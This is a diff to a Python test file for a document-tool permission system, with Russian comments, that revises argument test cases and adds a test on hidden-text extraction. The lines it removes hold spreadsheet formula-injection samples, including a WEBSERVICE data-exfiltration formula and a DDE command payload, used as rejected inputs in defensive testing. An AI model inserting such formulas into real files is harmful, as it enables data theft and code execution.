@@ -60,10 +60,12 @@ CASES = {
     'pages_merge': (['', '1-3', 'z', 'r2', '1-z', '9-3', '1-3;;2', '1,3,5-7;Z', 'R1-r3', ';'.join(['1'] * 16)],
                     ['0', 'r0', '1.5', 'x', 'rr2', 'zr', '1--3', '-3', '3-', 'all', many(41), 'x' * 206, 'r',
                      ';'.join(['1'] * 17), '1:3']),
-    'pages_split': (['', '1-3; 4-z', '2,5', 'z', 'r3-r1', ';'.join(['1'] * 20)],
-                    ['0', '1-', 'all', many(41), ';'.join(['1'] * 21), '1/2', 'r', 'rr1']),
+    'pages_split': (['', '1-3; 4-z', '2,5', 'z', 'r3-r1', ';'.join(['1'] * 40)],
+                    ['0', '1-', 'all', many(41), ';'.join(['1'] * 41), '1/2', 'r', 'rr1']),
     'read_format': (['markdown', 'html', 'HTML', 'Markdown', 'mArKdOwN'], ['md', 'text', 'pdf', ' html', '', 'markdown;html']),
-    'hidden': (['ignore', 'report', 'extract', 'IGNORE', 'Report'], ['show', 'all', 'true', ' extract', '', 'extract,report']),
+    # `extract` в стоковой роли нет (решение владельца 03.11): режим есть в коде — для отдельной роли.
+    'hidden': (['ignore', 'report', 'IGNORE', 'Report', 'rEpOrT'],
+               ['extract', 'EXTRACT', 'show', 'all', 'true', ' extract', '', 'extract,report']),
     'table_format': (['markdown', 'csv', 'CSV', 'Markdown', 'cSv'], ['xlsx', 'html', 'tsv', '', 'csv ', 'json']),
     'context': (['', 'срок действия договора', 'Какие штрафы предусмотрены?', 'What is the term?', 'x' * 1992, '?'],
                 ['x' * 1993, 'x' * 19920, 'x' * 199205, LONG, 'y' * 5000]),
@@ -83,11 +85,10 @@ CASES = {
             'XFD1048576', 'Sheet 1!row:2', 'TEXT:a'],
            ['', 'text:', 'paragraph:0', 'paragraph:-1', 'paragraph:3:4', 'slide:abc', 'A1B2', '1A', 'AAAA1', 'A0',
             'A1048577', 'B7.5', 'Лист[1]!A1', 'a!b!C1', 'row:0', 'cell:A1', ' B7', 'x' * 1993]),
+    # Формулу режет тело (режим `formulas` и белый список функций модуля), не право: право держит объём.
     'edit_content': (['', '12500', '=SUM(A1:A10)', '=Лист2!B3*2', 'Новый абзац текста.', 'Иванов;Петров;300', 'to:3',
-                      'see hyperlink docs', 'a|b'],
-                     ['=WEBSERVICE("https://x/?d="&A1)', '=HYPERLINK("http://x","клик")', "=cmd|' /C calc'!A0",
-                      '  =webservice(A1)', ' =FILTERXML(A1,"//a")', '=_xlfn.IMPORTXML(A1)', 'a;=INFO("directory")',
-                      "='\\\\host\\share\\[b.xlsx]S'!A1", '=[1]Sheet1!A1', 'x' * 19921]),
+                      'see hyperlink docs', 'a|b', 'x' * 19920],
+                     ['x' * 19921, 'x' * 20000, 'x' * 92050, LONG * 5, 'y' * 199205]),
     'chart_type': (['bar', 'line', 'pie', 'BAR', 'Pie'], ['area', 'column', 'scatter', '', 'bar ', 'donut']),
     'series': (['Выручка: [1, 2, 3]', '"A": {"Q1": 5, "Q2": 7}', 'A: [1]\nB: [2]', 'x' * 65536, 'Rating*: [1]'],
                ['', '   ', '\n\n', 'x' * 65537, 'x' * 1000000]),
@@ -169,6 +170,8 @@ KIND = {
     ('create_document_gost', 'standard'): 'gost', ('convert_document', 'file_path'): 'convert_source',
     ('convert_document', 'to'): 'convert_to', ('edit_document', 'file_path'): 'editable',
     ('edit_document', 'content'): 'edit_content', ('add_office_chart', 'type'): 'chart_type',
+    ('create_document', 'formulas'): 'flag', ('convert_document', 'formulas'): 'flag',
+    ('edit_document', 'formulas'): 'flag',
     ('add_office_chart', 'format'): 'chart_format', ('add_office_chart', 'stacked'): 'flag',
     ('add_office_shape', 'format'): 'shape_format', ('add_office_shape', 'text'): 'shape_text',
     ('render_page', 'dpi'): 'dpi_one', ('render_pages', 'dpi'): 'dpi_many', ('render_page', 'format'): 'render_format',
@@ -298,6 +301,19 @@ class RightsStand(DocumentsStandCase):
         """Перечень автофигур тела (и права) — ровно имена с геометрией в библиотеке рисования."""
         microviz = importlib.import_module('modules.documents.lib.microviz')
         self.assertEqual(self.engine.SHAPES, tuple(microviz.shape_names()))
+
+    async def test_operator_cannot_extract_hidden_text_and_the_default_passes(self):
+        """Решение владельца 03.11: `hidden=extract` в коде есть, в стоковой роли — нет; умолчание тула право проходит."""
+        _text, rights = role_rights()
+        spec = [right for right in rights if right['tool'] == 'read_document'][0]['arguments']['hidden']
+        with as_module('tester'):
+            tree = self.kernel.rules.kernel_parse_assertion_tree_non_atomic(spec['constraint'], 'yaml',
+                                                                             name='read_document.hidden', strict=True)
+            info = self.kernel.tools.kernel_find_tool_atomic('read_document', False)[0]
+        default = [argument.default for argument in info.arguments if argument.name == 'hidden'][0]
+        self.assertIs(await self.check(tree, default), True)
+        for mode in ('extract', 'Extract'):
+            self.assertIsNot(await self.check(tree, mode), True, mode)
 
     async def test_every_argument_has_a_real_constraint(self):
         _text, rights = role_rights()
